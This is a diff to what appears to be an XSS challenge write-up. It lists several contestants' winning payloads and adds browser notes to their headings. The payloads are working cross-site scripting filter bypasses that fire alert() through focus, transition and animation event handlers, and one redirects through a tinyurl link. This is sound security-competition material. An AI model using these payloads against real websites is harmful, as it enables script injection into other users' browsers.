@@ -574,26 +574,28 @@ Now for the most interesting part. The submissions of our fellow contestants. We
 'on<script>focus=location=[`index3/index2.php`,all[57].src,URL.split`/`.join`transition`]+on//cut=alert(URL)+style=/:1+id=x+tabindex=0#x
 ```
 
-### phiber
+### phiber, Chrome, no user interaction
 ```html
 'on<script>focus=location=[`index3/index2.php`,all[58].src,URL.replace(/\//g,`transition`)]+on/unload=alert(URL)+id=a+style=/:1s+tabindex=1#a
 ```
 
-### Ben Hayak
+### Ben Hayak, Chrome, no user interaction
 
 ```html
 'onfocus=location=`<script>index3/index2.php${all[58].src}%26xss='ontransitionunload='alert(URL)'`%2bURL+id=b+style=transition:1s+tabindex=0#b
 ```
 
-### Masato Kinugawa
+### Masato Kinugawa, Chrome, no user interaction
 ```html
 k/index2.php'o<script>nfocus=location=`index3/${all[56].src}%26xss='onanimationcut='alert(location)%26css=*{animation:a}@keyframes%2Ba{`+id=a+tabindex=0#a
 ```
 
-### Jontransitiuon Muller (very funny :P)
+### Jontransition Muller, Chrome, no user interaction
+
 ```html
 'onfocus<script>=location.href="//tinyurl.com/zr5n38y?%2526"%2bscripts[0].src.slice(42)%2b"%23x"+id=x+tabindex=1#x
 ```
+
 ```html
 'onanimationcut=alert(location)+id=x+tabindex=0&css=*{animation-name:a}@keyframes+a{} #85
 ```
